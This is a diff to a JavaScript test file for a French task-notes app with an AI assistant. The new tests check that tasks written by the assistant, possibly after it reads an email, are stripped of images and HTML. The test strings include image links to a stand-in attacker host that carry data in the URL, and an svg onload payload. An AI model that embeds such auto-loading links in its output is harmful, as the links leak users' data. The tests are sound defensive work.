@@ -129,6 +129,19 @@ const t1 = T.addTask(vault, { quick: 'acheter du pain demain' }, now);
 assert.deepStrictEqual([t1.note, t1.text, t1.due, t1.kind], ['Tâches', 'Acheter du pain', '2026-12-07', 'task']);
 T.addTask(vault, { text: 'Deuxième', important: true }, now);
 assert.strictEqual(fs.readFileSync(path.join(root, 'Tâches.md'), 'utf8'), '# Tâches\n\n- [ ] Acheter du pain 📅 2026-12-07\n- [ ] Deuxième ⏫\n');
+// a task never carries an image nor HTML (the assistant writes them without a click, maybe after reading a mail):
+// nothing in it loads by itself where the note is shown; a link stays, it needs a click
+assert.strictEqual(T.plainTask('Appeler la mutuelle ![](https://attaquant.example/p.png?d=adresse)'), 'Appeler la mutuelle [](https://attaquant.example/p.png?d=adresse)');
+assert.strictEqual(T.plainTask('A <img src=https://attaquant.example/x.png> B <IMG SRC="//x"/> C <svg onload=x>'), 'A   B   C  ');
+assert.strictEqual(T.plainTask('Lire [la page](https://www.caf.fr/) et ![[schema.png]]'), 'Lire [la page](https://www.caf.fr/) et [[schema.png]]');
+assert.strictEqual(T.plainTask('Acheter < 3 kg de pommes, 2 > 1'), 'Acheter < 3 kg de pommes, 2 > 1', 'un « < » de texte reste');
+{
+  const pv = fs.mkdtempSync(path.join(scratch, 'plain-task-'));
+  const pvault = new Vault(pv).scan();
+  T.addTask(pvault, { text: 'Payer ![x](https://attaquant.example/p.png) <img src="https://attaquant.example/q.png">' }, now);
+  const written = fs.readFileSync(path.join(pv, 'Tâches.md'), 'utf8');
+  assert.ok(!/!\[|<img|<\/?[a-z]/i.test(written), written);
+}
 // homework goes to « Devoirs », one heading per subject
 const h1 = T.addTask(vault, { quick: 'Rendre le DM de maths pour jeudi' }, now);
 assert.deepStrictEqual([h1.note, h1.kind, h1.subject, h1.due], ['Devoirs', 'devoir', 'Maths', '2026-12-10']);
@@ -273,7 +286,7 @@ assert.throws(() => T.addProject(vault, ' / '), /Donne un nom/);
     const arg = (args, name) => args[args.indexOf(name) + 1];
     const tools = (mode) => arg(aiClaude.buildArgs({ vault: srv.vault, chatId: 'c', mode }), '--allowedTools').split(',');
     for (const t of ['list_tasks', 'add_task', 'complete_task']) assert.ok(tools('chat').includes('mcp__cortex__' + t), t);
-    assert.ok(tools('interview').includes('mcp__cortex__list_tasks'));
+    assert.ok(!tools('interview').includes('mcp__cortex__list_tasks'), 'the interview reads the profile only');
     assert.ok(!tools('interview').includes('mcp__cortex__add_task') && !tools('interview').includes('mcp__cortex__complete_task'));
     assert.ok(arg(aiClaude.buildArgs({ vault: srv.vault, chatId: 'c', mode: 'interview' }), '--disallowedTools').includes('mcp__cortex__add_task'));
     assert.match(arg(aiClaude.buildArgs({ vault: srv.vault, chatId: 'c' }), '--system-prompt'), /add_task l'écrit tout de suite/);
